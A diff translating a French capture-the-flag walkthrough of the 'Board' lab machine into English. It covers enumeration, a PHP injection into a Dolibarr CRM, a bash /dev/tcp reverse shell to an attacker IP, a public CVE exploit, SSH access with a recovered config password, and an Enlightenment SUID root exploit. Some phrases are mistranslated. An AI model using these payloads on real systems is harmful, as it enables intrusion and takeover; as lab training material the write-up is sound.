@@ -35,21 +35,21 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (775).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (776).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.11 -oG allPorts
@@ -57,15 +57,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.11 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{CA076EB7-6467-41EB-9F5E-A6BBD3415CC8}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (22,80)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (22.80)
 
 <figure><img src="../../../.gitbook/assets/image (777).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.11.11 -oN targeted
@@ -75,39 +75,39 @@ nmap -sCV -p22,80 10.10.11.11 -oN targeted
 
 ## Port 80 - HTTP
 
-**Analyse avec WhatWeb :** Nous identifions un email contenant un nom de domaine : `board.htb`.
+**Analysis with WhatWeb:** We identify an email containing a domain name: `board.htb`.
 
 <figure><img src="../../../.gitbook/assets/image (779).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names into IP addresses via DNS, we insert the domain name associated with its IP address into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/image (780).png" alt="" width="563"><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (781).png" alt=""><figcaption></figcaption></figure>
 
-## Énumération Web
+## Web Enumeration
 
-**Recherche de directories avec Feroxbuster :**
+**Search for directories with Feroxbuster:**
 
 ```bash
 feroxbuster -u http://board.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
 ```
 
-Aucun résultat pertinent n’est trouvé.
+No relevant results found.
 
 <figure><img src="../../../.gitbook/assets/image (782).png" alt=""><figcaption></figcaption></figure>
 
-**Énumération des sous-domaines avec Gobuster :**
+**Enumeration of subdomains with Gobuster:**
 
 ```bash
 gobuster vhost -u http://board.htb/ --append-domain -w /usr/share/SecLists/Discovery/DNS/subdomains-top1million-110000.txt -t 200
 ```
 
-Nous découvrons un sous-domaine : `crm.board.htb`..
+We discover a subdomain: `crm.board.htb`..
 
 <figure><img src="../../../.gitbook/assets/{D61F13B4-4E09-42B7-97FA-0D6C5D99248B}.png" alt=""><figcaption></figcaption></figure>
 
-Nous l’ajoutons à `/etc/hosts`
+We add it to `/etc/hosts`
 
 <figure><img src="../../../.gitbook/assets/image (783).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -115,7 +115,7 @@ Nous l’ajoutons à `/etc/hosts`
 
 <figure><img src="../../../.gitbook/assets/{82BF6075-0650-49E9-804E-8A4335B3352E}.png" alt=""><figcaption></figcaption></figure>
 
-**Connexion sans authentification :** Une tentative de connexion avec des identifiants aléatoires connecte en tant qu’administrateur mais sans permissions.
+**Connection without authentication:** A connection attempt with random credentials logs in as administrator but without permissions.
 
 <figure><img src="../../../.gitbook/assets/{BB128B85-5003-4442-8204-49C16AF1B2FE}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -123,9 +123,9 @@ Nous l’ajoutons à `/etc/hosts`
 
 ### **Exploitation Manuelle**
 
-**Création d’un site malveillant :**
+**Creation of a malicious site:**
 
-Dans la section de création de site, nous insérons un code PHP malveillant :
+In the site creation section, we insert malicious PHP code:
 
 <figure><img src="../../../.gitbook/assets/{57D72273-2C7D-4109-8D87-B8FC96C2E949}.png" alt=""><figcaption></figcaption></figure>
 
@@ -135,19 +135,19 @@ Dans la section de création de site, nous insérons un code PHP malveillant :
 
 <figure><img src="../../../.gitbook/assets/image (789).png" alt=""><figcaption></figcaption></figure>
 
-Nous confirmons l’exécution de commandes.
+We confirm the execution of orders.
 
 <figure><img src="../../../.gitbook/assets/image (790).png" alt=""><figcaption></figcaption></figure>
 
 **Reverse Shell :**
 
-Mise en écoute :
+Listening:
 
 ```bash
 nc -nvlp 443
 ```
 
-Code PHP pour reverse shell :
+Code PHP pour reverse shell:
 
 ```php
 <?phP
@@ -161,15 +161,15 @@ system($_GET['bash -c "bash -i >%26 /dev/tcp/10.10.14.47/443 0>%261"']);
 
 {% embed url="https://github.com/Rubikcuv5/cve-2023-30253" %}
 
-**Installation des dépendances :**
+**Installation of dependencies:**
 
 ```bash
 pip3 install -r requirements.txt 
 ```
 
-**Exécution du script :**
+**Executing the script:**
 
-Test de commande (whoami)
+Test order (whoami)
 
 ```bash
 python3 exploit.py --url http://crm.board.htb -u admin -p admin -c whoami
@@ -200,27 +200,27 @@ stty rows 44 columns 184
 
 ## User Pivoting - Larissa
 
-L'objectif est de réaliser un pivoting vers l'utilisateur **larissa**.
+The objective is to pivot towards the user **larissa**.
 
 <figure><img src="../../../.gitbook/assets/{733E7776-95B5-442F-9392-E741F2B86852}.png" alt=""><figcaption></figcaption></figure>
 
-### Énumération d'informations
+### Enumeration of information
 
-Dans le répertoire `web` situé dans `htbdocs`, nous trouvons un dossier nommé `conf` contenant un fichier **conf.php**. Ce fichier contient les informations suivantes :
+In the `web` directory located in `htbdocs`, we find a folder named `conf` containing a **conf.php** file. This file contains the following information:
 
 <figure><img src="../../../.gitbook/assets/image (791).png" alt=""><figcaption></figcaption></figure>
 
 * password: `serverfun2$2023`!!
 
-#### Connexion SSH
+#### SSH connection
 
-Avec les informations récupérées, essayons de nous connecter à la machine via SSH :
+With the information retrieved, let's try to connect to the machine via SSH:
 
 ```bash
 ssh larissa@10.10.11.11
 ```
 
-**Résultat :** La connexion fonctionne.
+**Result:** The connection works.
 
 <figure><img src="../../../.gitbook/assets/{14CBF43C-5C33-4E8F-BF0D-3ED2C65DE848}.png" alt=""><figcaption></figcaption></figure>
 
@@ -232,27 +232,27 @@ ssh larissa@10.10.11.11
 
 ### SUID - Enlightenment
 
-Nous commençons par rechercher les fichiers SUID appartenant à notre utilisateur. Pour ce faire, exécutez la commande suivante :
+We start by searching for SUID files owned by our user. To do this, run the following command:
 
 ```bash
 find / -perm -4000 2>/dev/null
 ```
 
-En analysant la sortie, nous remarquons la présence du binaire **enlightenment**.
+Analyzing the output, we notice the presence of the **enlightenment** binary.
 
 <figure><img src="../../../.gitbook/assets/image (769).png" alt=""><figcaption></figcaption></figure>
 
-Nous explorons les vulnérabilités associées à ce binaire. Après quelques recherches, nous identifions un exploit applicable pour la version **0.25.4**.
+We are exploring vulnerabilities associated with this binary. After some research, we identify an exploit applicable for version **0.25.4**.
 
 {% embed url="https://www.exploit-db.com/exploits/51180" %}
 
 <figure><img src="../../../.gitbook/assets/image (770).png" alt=""><figcaption></figcaption></figure>
 
-Cependant, en vérifiant la version actuelle d'Enlightenment installée sur le système, nous trouvons qu'il s'agit de la version **0.23.1**, une version plus ancienne.
+However, checking the current version of Enlightenment installed on the system, we find that it is version **0.23.1**, an older version.
 
 <figure><img src="../../../.gitbook/assets/image (771).png" alt=""><figcaption></figcaption></figure>
 
-Nous testons l'exploit suivant pour exploiter la vulnérabilité :
+We are testing the following exploit to exploit the vulnerability:
 
 ```bash
 #!/usr/bin/bash
@@ -271,7 +271,7 @@ rm -rf /tmp/net
 ./exploit.sh
 ```
 
-Après l'exécution de l'exploit, nous obtenons un shell avec les privilèges root.
+After running the exploit, we get a shell with root privileges.
 
 <figure><img src="../../../.gitbook/assets/image (772).png" alt=""><figcaption></figcaption></figure>
 
